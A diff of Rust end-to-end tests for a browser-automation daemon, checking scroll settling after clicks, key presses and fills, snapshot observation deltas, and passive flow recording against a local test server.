+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(CLICK_RAF_SMOOTH_SCROLLTO_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        1500,
+        "the click must wait for the deferred scroll it started: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click that starts a smooth scroll inside an overflow container returns
+/// only once that container has settled on its target offset.
+#[tokio::test]
+#[ignore]
+async fn e2e_overflow_container_smooth_scroll_settles() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(OVERFLOW_SMOOTH_SCROLLTO_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        evaluate_value(
+            &mut state,
+            "Math.round(document.getElementById('box').scrollTop)"
+        )
+        .await,
+        json!(800),
+        "the click must return once the container's smooth scroll has settled: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A button whose click animates an overflow container from its own animation
+/// frames, so the container is still scrolling one frame after the click.
+const RAF_OVERFLOW_SCROLL_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0}#go{display:block;margin:8px}",
+    "#box{width:300px;height:200px;overflow:auto}#tall{height:2000px}",
+    "</style></head><body><button id='go'>Go</button>",
+    "<div id='box'><div id='tall'></div></div><script>",
+    "document.getElementById('go').addEventListener('click', () => {",
+    "const box = document.getElementById('box');",
+    "const step = () => { box.scrollTop += 40; if (box.scrollTop < 800) requestAnimationFrame(step); };",
+    "requestAnimationFrame(step);",
+    "});",
+    "</script></body></html>"
+);
+
+/// A page whose key press animates an overflow container from its own animation
+/// frames, so the scroll is still running after the command's frame settle.
+const RAF_OVERFLOW_SCROLL_KEY_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0}#box{width:300px;height:200px;overflow:auto}#tall{height:2000px}",
+    "</style></head><body>",
+    "<div id='box'><div id='tall'></div></div><script>",
+    "document.addEventListener('keydown', (e) => {",
+    "if (e.key !== 'PageDown') return;",
+    "const box = document.getElementById('box');",
+    "const step = () => { box.scrollTop += 40; if (box.scrollTop < 800) requestAnimationFrame(step); };",
+    "requestAnimationFrame(step);",
+    "});",
+    "</script></body></html>"
+);
+
+/// A click on default owned Chrome, where smooth scrolling is disabled, returns
+/// only once the overflow scroll its own animation frame started has finished.
+#[tokio::test]
+#[ignore]
+async fn e2e_default_chrome_waits_for_a_raf_overflow_scroll() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(RAF_OVERFLOW_SCROLL_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        evaluate_value(
+            &mut state,
+            "Math.round(document.getElementById('box').scrollTop)"
+        )
+        .await,
+        json!(800),
+        "a click must wait for the overflow scroll it started in an animation frame: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A key press on default owned Chrome returns only once the overflow scroll its
+/// own animation frame started has finished.
+#[tokio::test]
+#[ignore]
+async fn e2e_default_chrome_waits_for_a_raf_overflow_scroll_after_a_key() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(RAF_OVERFLOW_SCROLL_KEY_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "press", "action": "press", "key": "PageDown" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        evaluate_value(
+            &mut state,
+            "Math.round(document.getElementById('box').scrollTop)"
+        )
+        .await,
+        json!(800),
+        "a key press must wait for the overflow scroll it started in an animation frame: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// Filling an off-screen input on a smooth-scrolling page waits out the scroll
+/// its focus handler starts, so the offset is already final when `fill` returns.
+#[tokio::test]
+#[ignore]
+async fn e2e_fill_offscreen_input_smooth_focus_scroll_settles() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(SMOOTH_FOCUS_FILL_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "fill", "action": "fill", "selector": "#target", "value": "hello" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        2200,
+        "the fill must return once the focus scroll has settled: {resp}"
+    );
+    assert_eq!(
+        evaluate_value(&mut state, "document.getElementById('target').value").await,
+        json!("hello"),
+        "the fill must land in the off-screen input: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click inside a cross-origin frame that starts a smooth scroll returns only
+/// once that frame has reached its target offset.
+#[tokio::test]
+#[ignore]
+async fn e2e_oopif_click_smooth_scroll_settles() {
+    let (port, _server) = start_click_smooth_oopif_server().await;
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": format!("http://127.0.0.1:{port}/")
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    wait_for_oopif_frame(&mut state, "/child.html").await;
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "frame", "action": "frame", "selector": "#oopif" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    let resp = execute_command(
+        &json!({ "id": "read", "action": "evaluate", "script": "Math.round(window.scrollY)" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        1200,
+        "the cross-origin frame must settle on its target offset: {resp}"
     );
 
     let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
@@ -36057,4 +42258,1321 @@ async fn e2e_campaign_aria_disabled_is_enabled() {
 
     assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
     server.abort();
+}
+
+fn observe_data(resp: &Value) -> &Value {
+    resp.get("data")
+        .and_then(|data| data.get("observation"))
+        .unwrap_or_else(|| panic!("no observation in {resp}"))
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_click_twice_and_revision_continuity() {
+    // The page is large enough that the change is a delta, not a full fallback.
+    let items: String = (1..=30)
+        .map(|i| format!("<li><button>Item {i}</button></li>"))
+        .collect();
+    let html = format!(
+        "<!doctype html><title>observe</title><ul>{items}</ul>{}",
+        "<button id='next' onclick=\"this.textContent = this.textContent === 'Click' ? 'Clicked once' : 'Click'\">Click</button>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let first = execute_command(
+        &json!({ "id": "3", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&first);
+    let snapshot = &observe_data(&first)["snapshot"];
+    assert_eq!(snapshot["kind"], "full", "{first}");
+    assert_eq!(snapshot["revision"], 1, "{first}");
+
+    let second = execute_command(
+        &json!({ "id": "4", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&second);
+    let snapshot = &observe_data(&second)["snapshot"];
+    assert_eq!(snapshot["kind"], "delta", "{second}");
+    assert_eq!(snapshot["baseRevision"], 1, "{second}");
+    assert_eq!(snapshot["revision"], 2, "{second}");
+
+    // The next explicit delta snapshot continues the observation's series (O7).
+    let follow = execute_command(
+        &json!({ "id": "5", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(
+        get_data(&follow)["snapshot"]["baseRevision"],
+        2,
+        "{}",
+        get_data(&follow)
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_dialog_skipped_without_snapshot() {
+    let html = "<!doctype html><button id='ask' onclick=\"confirm('leave?')\">Ask</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let click = execute_command(
+        &json!({
+            "id": "3",
+            "action": "click",
+            "selector": "#ask",
+            "observe": true,
+            "settings": { "no-auto-dialog": true }
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&click);
+    assert_eq!(get_data(&click)["dialogOpened"], true, "{click}");
+    assert_eq!(observe_data(&click)["skipped"], "dialog", "{click}");
+    assert!(
+        observe_data(&click).get("snapshot").is_none(),
+        "a dialog reply must not carry a snapshot: {click}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "dialog", "response": "dismiss" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_failed_click_has_no_observation() {
+    let html = "<!doctype html><button id='go'>Go</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let failed = execute_command(
+        &json!({ "id": "3", "action": "click", "selector": "#missing", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(failed["success"], false, "{failed}");
+    assert!(
+        failed
+            .get("data")
+            .and_then(|data| data.get("observation"))
+            .is_none(),
+        "a failed action must not carry an observation: {failed}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_wait_text_returns_delta() {
+    // Enough fixed rows that the late result still yields a delta, not a full fallback.
+    let items: String = (1..=30)
+        .map(|i| format!("<li><button>Item {i}</button></li>"))
+        .collect();
+    let html = format!(
+        "<!doctype html><title>wait</title><ul>{items}</ul><input id='q'><script>\
+         document.getElementById('q').addEventListener('input', () => {{\
+           setTimeout(() => {{\
+             const results = document.createElement('div');\
+             results.id = 'results';\
+             results.innerHTML = '<button id=\"item\">Result Alpha</button>';\
+             document.body.appendChild(results);\
+           }}, 300);\
+         }});\
+         </script>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let baseline = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&baseline);
+    assert_eq!(get_data(&baseline)["snapshot"]["revision"], 1, "{baseline}");
+    assert!(
+        !get_data(&baseline)["snapshot"]["tree"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("Result Alpha"),
+        "the baseline must be recorded before the result appears: {baseline}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "fill", "selector": "#q", "value": "alpha" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let waited = execute_command(
+        &json!({ "id": "5", "action": "wait", "text": "Result Alpha", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&waited);
+    let snapshot = &observe_data(&waited)["snapshot"];
+    assert_eq!(snapshot["kind"], "delta", "{waited}");
+    assert_eq!(snapshot["baseRevision"], 1, "{waited}");
+    assert!(
+        snapshot.to_string().contains("Result Alpha"),
+        "the delta must carry the element the wait observed: {waited}"
+    );
+
+    let missing = execute_command(
+        &json!({
+            "id": "6",
+            "action": "wait",
+            "text": "NeverAppears",
+            "timeout": 200,
+            "observe": true
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(missing["success"], false, "{missing}");
+    let error = missing
+        .get("error")
+        .and_then(Value::as_str)
+        .unwrap_or_default()
+        .to_lowercase();
+    assert!(
+        error.contains("timeout") || error.contains("timed out"),
+        "the failed wait must report its timeout: {missing}"
+    );
+    assert!(
+        missing
+            .get("data")
+            .and_then(|data| data.get("observation"))
+            .is_none(),
+        "a failed wait must not carry an observation: {missing}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_flow_does_not_record_observation() {
+    let html =
+        "<!doctype html><button id='next' onclick=\"this.textContent='Done'\">Click</button>";
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+
+    state.flow.begin_capture(None);
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "click", "selector": "#next" }),
+            &mut state,
+        )
+        .await,
+    );
+    let plain = execute_command(&json!({ "id": "4", "action": "flow_steps" }), &mut state).await;
+    assert_success(&plain);
+    let plain_steps = get_data(&plain)["steps"]
+        .as_array()
+        .expect("flow steps")
+        .len();
+
+    // The same click with an observation records the same number of steps (O5).
+    state.flow.begin_capture(None);
+    let observed = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#next", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&observed);
+    observe_data(&observed);
+    let observed_steps =
+        execute_command(&json!({ "id": "6", "action": "flow_steps" }), &mut state).await;
+    assert_success(&observed_steps);
+    let observed_steps = get_data(&observed_steps)["steps"]
+        .as_array()
+        .expect("flow steps")
+        .len();
+
+    assert_eq!(plain_steps, 1, "{plain}");
+    assert_eq!(
+        observed_steps, plain_steps,
+        "an observation must not record a flow step: {observed_steps}"
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_navigate_and_frame_full() {
+    let html = concat!(
+        "<!doctype html><button id='go'>Go</button>",
+        "<iframe id='f' srcdoc=\"<button id='inner'>Inner</button>\"></iframe>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let nav = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url, "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&nav);
+    assert_eq!(observe_data(&nav)["snapshot"]["kind"], "full", "{nav}");
+
+    // A baseline at this URL: without `full`, the framed observation would be a delta.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(
+        state.active_frame_id.is_some(),
+        "the frame command must select a frame"
+    );
+
+    let scoped = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#inner", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&scoped);
+    let observation = observe_data(&scoped);
+    let tree = observation["snapshot"]
+        .as_str()
+        .unwrap_or_else(|| panic!("a frame-scoped observation is a plain full tree: {scoped}"));
+    assert!(tree.contains("Inner"), "{scoped}");
+    assert!(observation.get("origin").is_some(), "{scoped}");
+
+    // Leaving the frame, the tab's delta baseline is still the one the explicit
+    // snapshot recorded: the frame observation moved no revision (O8b).
+    state.active_frame_id = None;
+    let follow = execute_command(
+        &json!({ "id": "6", "action": "snapshot", "delta": true, "interactive": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(
+        get_data(&follow)["snapshot"]["baseRevision"],
+        2,
+        "the frame observation must not clobber the tab baseline: {}",
+        get_data(&follow)
+    );
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_observe_frame_drops_tab_baseline_selector() {
+    let html = concat!(
+        "<!doctype html><div id='app'><button id='go'>Go</button></div>",
+        "<iframe id='f' srcdoc=\"<button id='inner'>Inner</button>\"></iframe>"
+    );
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await,
+    );
+    // Establish a selector-scoped tab baseline (`#app` does not exist inside `#f`).
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "snapshot", "delta": true, "interactive": true, "selector": "#app" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let scoped = execute_command(
+        &json!({ "id": "5", "action": "click", "selector": "#inner", "observe": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&scoped);
+    let observation = observe_data(&scoped);
+    assert!(
+        observation.get("error").is_none(),
+        "tab selector #app must not be replayed inside the frame: {scoped}"
+    );
+    let tree = observation["snapshot"]
+        .as_str()
+        .unwrap_or_else(|| panic!("expected plain full frame tree: {scoped}"));
+    assert!(tree.contains("Inner"), "{scoped}");
+
+    state.active_frame_id = None;
+    let follow = execute_command(
+        &json!({ "id": "6", "action": "snapshot", "delta": true, "interactive": true, "selector": "#app" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&follow);
+    assert_eq!(get_data(&follow)["snapshot"]["baseRevision"], 1, "{follow}");
+
+    assert_success(&execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await);
+}
+
+/// A page whose search box debounces a `fetch` of the rows it shows, so the
+/// request a flow records is made while the command after the `fill` runs.
+const PASSIVE_TABLE_PAGE: &str = r#"<!doctype html>
+<title>Rows</title>
+<input id="search" type="search" aria-label="Search rows">
+<ul id="rows"></ul>
+<script>
+let timer;
+document.getElementById('search').addEventListener('input', (event) => {
+  clearTimeout(timer);
+  timer = setTimeout(async () => {
+    const response = await fetch('/table/api/rows?q=' + encodeURIComponent(event.target.value));
+    const body = await response.json();
+    document.getElementById('rows').innerHTML = body.rows.map((row) => '<li>' + row.name + '</li>').join('');
+  }, 120);
+});
+</script>
+"#;
+
+/// A page whose form posts natively, so the write is a `Document` navigation
+/// and a passive recording keeps no request for it. Its search box debounces a
+/// `fetch` the same way the table page does, so the flow has a request and a
+/// param to answer with.
+const PASSIVE_FORM_PAGE: &str = r#"<!doctype html>
+<title>Order</title>
+<input id="search" type="search" aria-label="Search rows">
+<ul id="rows"></ul>
+<form id="order" method="post" action="/form/orders">
+  <input name="q" value="Kettle">
+  <button id="place" type="submit">Place order</button>
+</form>
+<script>
+let timer;
+document.getElementById('search').addEventListener('input', (event) => {
+  clearTimeout(timer);
+  timer = setTimeout(async () => {
+    const response = await fetch('/form/api/rows?q=' + encodeURIComponent(event.target.value));
+    const body = await response.json();
+    document.getElementById('rows').innerHTML = body.rows.map((row) => '<li>' + row.name + '</li>').join('');
+  }, 120);
+});
+</script>
+"#;
+
+/// What a native form POST answers with: an HTML document, not a flow request.
+const PASSIVE_ORDER_PAGE: &str = "<!doctype html><title>Placed</title><p id='placed'>Placed</p>";
+
+/// A page whose password field lives inside a frame, so the top document's
+/// focused element is the `<iframe>` and never the field itself.
+const PASSIVE_FRAME_PAGE: &str = r#"<!doctype html>
+<title>Sign in</title>
+<iframe id="signin" src="/frame/inner" width="320" height="120"></iframe>
+"#;
+
+/// The frame's own page: a password field that asks the site for rows as it is
+/// typed into, so the value reaches a request a flow would keep.
+const PASSIVE_FRAME_INNER: &str = r#"<!doctype html>
+<title>Sign in</title>
+<label for="pw">Password</label>
+<input id="pw" type="password" aria-label="Password">
+<ul id="rows"></ul>
+<script>
+let timer;
+document.getElementById('pw').addEventListener('input', (event) => {
+  clearTimeout(timer);
+  timer = setTimeout(async () => {
+    const response = await fetch('/frame/api/rows?q=' + encodeURIComponent(event.target.value));
+    const body = await response.json();
+    document.getElementById('rows').innerHTML = body.rows.map((row) => '<li>' + row.name + '</li>').join('');
+  }, 120);
+});
+</script>
+"#;
+
+struct PassiveFixture {
+    site: String,
+    log: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl PassiveFixture {
+    fn hits(&self, needle: &str) -> usize {
+        self.log
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|line| line.contains(needle))
+            .count()
+    }
+
+    fn table_url(&self) -> String {
+        format!("{}/table/", self.site)
+    }
+}
+
+impl Drop for PassiveFixture {
+    fn drop(&mut self) {
+        self.server.abort();
+    }
+}
+
+async fn passive_fixture() -> PassiveFixture {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let log: Arc<Mutex<Vec<String>>> = Arc::new(Mutex::new(Vec::new()));
+    let site_log = log.clone();
+    let server = tokio::spawn(async move {
+        loop {
+            let (mut stream, _) = listener.accept().await.unwrap();
+            let mut data = Vec::new();
+            let mut chunk = [0u8; 4096];
+            loop {
+                let n = stream.read(&mut chunk).await.unwrap_or(0);
+                if n == 0 {
+                    break;
+                }
+                data.extend_from_slice(&chunk[..n]);
+                if String::from_utf8_lossy(&data).contains("\r\n\r\n") {
+                    break;
+                }
+            }
+            let text = String::from_utf8_lossy(&data).to_string();
+            let first = text.lines().next().unwrap_or("").to_string();
+            let mut parts = first.split_whitespace();
+            let method = parts.next().unwrap_or("").to_string();
+            let path = parts.next().unwrap_or("").to_string();
+            // A POST sends a body after its headers: read it fully, so the
+            // answer is not written while the browser is still sending.
+            if method == "POST" {
+                let header_end = text.find("\r\n\r\n").map(|at| at + 4).unwrap_or(0);
+                let length: usize = text
+                    .split("\r\n")
+                    .find_map(|line| {
+                        let line = line.to_ascii_lowercase();
+                        line.strip_prefix("content-length:")
+                            .and_then(|v| v.trim().parse().ok())
+                    })
+                    .unwrap_or(0);
+                while data.len() < header_end + length {
+                    let n = stream.read(&mut chunk).await.unwrap_or(0);
+                    if n == 0 {
+                        break;
+                    }
+                    data.extend_from_slice(&chunk[..n]);
+                }
+            }
+            site_log
+                .lock()
+                .unwrap()
+                .push(format!("site {} {}", method, path));
+            let route = path.split('?').next().unwrap_or("").to_string();
+            let (status, ctype, body) = match (method.as_str(), route.as_str()) {
+                ("GET", "/table/") => ("200 OK", "text/html", PASSIVE_TABLE_PAGE.to_string()),
+                ("GET", "/form/") => ("200 OK", "text/html", PASSIVE_FORM_PAGE.to_string()),
+                ("GET", "/frame/") => ("200 OK", "text/html", PASSIVE_FRAME_PAGE.to_string()),
+                ("GET", "/frame/inner") => ("200 OK", "text/html", PASSIVE_FRAME_INNER.to_string()),
+                ("POST", "/form/orders") => ("200 OK", "text/html", PASSIVE_ORDER_PAGE.to_string()),
+                ("GET", "/form/api/rows")
+                | ("GET", "/table/api/rows")
+                | ("GET", "/frame/api/rows") => {
+                    let query = path.split_once("q=").map(|(_, q)| q).unwrap_or("");
+                    let query = urlencoding::decode(query).unwrap_or_default().to_string();
+                    let rows: Vec<String> = [("Kettle", 1), ("Crimson", 2)]
+                        .into_iter()
+                        .filter(|(name, _)| name.contains(&query))
+                        .map(|(name, id)| format!(r#"{{"id":{id},"name":"{name}"}}"#))
+                        .collect();
+                    (
+                        "200 OK",
+                        "application/json",
+                        format!(r#"{{"rows":[{}],"total":{}}}"#, rows.join(","), rows.len()),
+                    )
+                }
+                _ => ("404 Not Found", "application/json", "{}".to_string()),
+            };
+            let response = format!(
+                "HTTP/1.1 {}\r\nContent-Type: {}\r\nContent-Length: {}\r\nCache-Control: no-store\r\nConnection: close\r\n\r\n{}",
+                status,
+                ctype,
+                body.len(),
+                body
+            );
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    PassiveFixture {
+        site: format!("http://127.0.0.1:{port}"),
+        log,
+        server,
+    }
+}
+
+fn files_under(dir: &std::path::Path) -> Vec<String> {
+    let mut out = Vec::new();
+    let Ok(entries) = std::fs::read_dir(dir) else {
+        return out;
+    };
+    for entry in entries.flatten() {
+        let path = entry.path();
+        if path.is_dir() {
+            out.extend(files_under(&path));
+        } else {
+            out.push(path.to_string_lossy().to_string());
+        }
+    }
+    out
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_auto_record_distills_on_close_and_reuses_next_session() {
+    let fx = passive_fixture().await;
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_FLOW_AUTO",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+    ]);
+    guard.remove("AGENT_BROWSER_FLOW_AUTO");
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+
+    // Session 1 records passively: no `--capture flow` and no `flow save`.
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    let page = fx.table_url();
+    assert_success(
+        &exec(
+            &json!({ "id": "1", "action": "navigate", "url": page }),
+            &mut state,
+        )
+        .await,
+    );
+    assert!(state.flow_passive, "a local CDP session records passively");
+    assert!(!state.flow.active(), "nothing asked for a capture");
+    let filled = exec(
+        &json!({ "id": "2", "action": "fill", "selector": "#search", "value": "Kettle" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&filled);
+    assert!(
+        filled.get("recorded").is_none(),
+        "a passive step is not reported: {filled}"
+    );
+    assert_success(
+        &exec(
+            &json!({ "id": "3", "action": "wait", "timeout": 400 }),
+            &mut state,
+        )
+        .await,
+    );
+    // Submitting types nothing, so it is no reason to drop the recording.
+    assert_success(
+        &exec(
+            &json!({ "id": "4", "action": "press", "key": "Enter" }),
+            &mut state,
+        )
+        .await,
+    );
+    // The debounced fetch lands while the `wait` runs; its body has to be on
+    // the passive entry before the session closes.
+    let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+    while !state
+        .passive_entries
+        .iter()
+        .any(|entry| entry.response_body.is_some())
+        && std::time::Instant::now() < deadline
+    {
+        let _ = state.drain_cdp_events_background().await;
+        tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+    }
+    assert_eq!(
+        fx.hits("GET /table/api/rows?q=Kettle"),
+        1,
+        "the page fetched the rows once: {:#?}",
+        fx.log.lock().unwrap()
+    );
+    assert_eq!(state.passive_entries.len(), 1, "one request kept");
+    let closed = exec(&json!({ "id": "5", "action": "close" }), &mut state).await;
+    assert_success(&closed);
